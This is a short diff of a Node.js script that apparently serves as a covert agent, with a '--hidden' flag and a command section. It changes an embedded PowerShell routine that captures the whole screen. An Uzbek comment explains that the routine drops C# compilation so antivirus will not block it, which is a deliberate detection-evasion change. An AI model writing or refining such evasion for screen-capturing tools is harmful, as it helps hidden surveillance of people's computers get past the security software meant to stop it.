@@ -23,7 +23,7 @@ const readline = require("node:readline");
 const { spawn, execFile, execFileSync } = require("node:child_process");
 const crypto = require("node:crypto");
 
-const VERSION = "1.6.6";
+const VERSION = "1.6.7";
 const WIN = process.platform === "win32";
 const ARGS = process.argv.slice(2);
 const HIDDEN = ARGS.includes("--hidden");
@@ -441,8 +441,7 @@ async function knownFolder(name) {
 
 // ---------------------------------------------------------------- buyruqlar
 const SHOT_PS = `
-Add-Type 'using System;using System.Runtime.InteropServices;public class AresDpi{[DllImport("user32.dll")]public static extern bool SetProcessDPIAware();}'
-[AresDpi]::SetProcessDPIAware() | Out-Null
+# C# kompilyatsiya (csc.exe) YO'Q — antivirus bloklamasligi uchun. Faqat tayyor .NET assemblylar yuklanadi.
 Add-Type -AssemblyName System.Windows.Forms,System.Drawing
 $b=[System.Windows.Forms.SystemInformation]::VirtualScreen
 $bmp=New-Object System.Drawing.Bitmap $b.Width,$b.Height
